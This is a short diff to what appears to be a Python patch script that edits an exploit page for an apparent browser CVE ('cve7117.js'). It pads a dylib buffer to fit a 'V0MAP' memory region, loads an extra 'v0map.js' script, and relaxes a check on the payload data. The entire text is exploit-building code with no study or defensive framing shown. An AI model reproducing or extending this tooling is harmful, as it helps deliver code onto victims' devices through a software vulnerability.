@@ -26,6 +26,8 @@ src = src[:i] + "    var names=[];" + src[j:]
 src = src.replace('if(!payloadData||!dylibData){ mark(\'RESULT noaddr\'); return; }',
                   'if(!dylibData){ mark(\'RESULT noaddr\'); return; }')
 
+src = src.replace("window.__tessera_dylib=dylibBuf;",
+                  "window.__tessera_dylib=dylibBuf;\n    dylibBuf=(function(b){var n=V0MAP.size+0x2000;if(b.length>=n)return b;var x=new Uint8Array(n);x.set(b);return x;})(dylibBuf);")
 src = src.replace('<script src="cve7117.js?v=9"></script>',
                   '<script src="cve7117.js?v=9"></script>\n<script src="v0map.js?v=1"></script>')
 
